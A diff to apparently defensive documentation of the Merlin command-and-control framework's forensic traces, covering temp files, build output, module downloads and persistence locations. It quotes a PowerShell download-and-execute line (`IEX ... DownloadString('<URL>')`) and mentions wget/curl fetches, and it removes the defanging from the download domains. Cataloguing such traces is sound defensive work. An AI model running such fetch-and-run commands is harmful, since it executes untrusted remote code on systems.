@@ -141,7 +141,8 @@ the start, or the container's `WORKDIR`.
 ### Logs and temp files
 
 The logs are under Server and client state. The server makes no temporary files: no `TempDir`,
-`CreateTemp` or `MkdirTemp` call exists in `main.go` or `pkg/`. Build output goes to `data/temp/`
+`CreateTemp` or `MkdirTemp` call exists in `main.go` or `pkg/` outside tests (the only hits are
+`t.TempDir()` in three `_test.go` files). Build output goes to `data/temp/`
 (above) and, for the agent's `Makefile`, to `bin/v<version>/<commit>/` in the agent's source
 folder ([Makefile:19](https://github.com/Ne0nd0g/merlin-agent/blob/e68a5e810cbd269622b5617ae8cd5c22c6b82005/Makefile#L19)).
 
@@ -307,10 +308,10 @@ Agent build defaults, each a `Makefile` variable or a command-line flag of the a
   Docker image; its fallback certificate names the organization `Merlin` (Credentials and secrets).
 - Module downloads from the target: the PowerShell modules run
   `IEX (New-Object Net.WebClient).DownloadString('<URL>')` against a third-party script on
-  `raw.githubusercontent[.]com` (for example
+  `raw.githubusercontent.com` (for example
   [Invoke-ADSBackdoor.json:25](https://github.com/Ne0nd0g/merlin/blob/93d6898783014a1ef301466cafe8cc4cc340b969/data/modules/windows/x64/powershell/persistence/Invoke-ADSBackdoor.json#L25)),
-  and the Linux modules use `wget` or `curl` against `raw.githubusercontent[.]com` or
-  `gist.githubusercontent[.]com` (Files written).
+  and the Linux modules use `wget` or `curl` against `raw.githubusercontent.com` or
+  `gist.githubusercontent.com` (Files written).
 
 ### What the operating system records
 
@@ -323,7 +324,8 @@ Agent build defaults, each a `Makefile` variable or a command-line flag of the a
   [Temp directories](../offensive-frameworks.md#temp-directories).
 - Crontab, `~/.bashrc`, `/etc/ld.so.preload` and Run-key persistence:
   [Persistence locations](../offensive-frameworks.md#persistence-locations).
-- A service made through `Invoke-WMILM`: [Service install](../offensive-frameworks.md#service-install).
+- A service made through `Invoke-WMILM`:
+  [Service install](../offensive-frameworks.md#service-install).
 - Commands run through `/bin/sh -c` are not typed into an interactive shell:
   [Shells](../offensive-frameworks.md#shells).
 - Agent check-ins seen by a proxy or web server in the path:
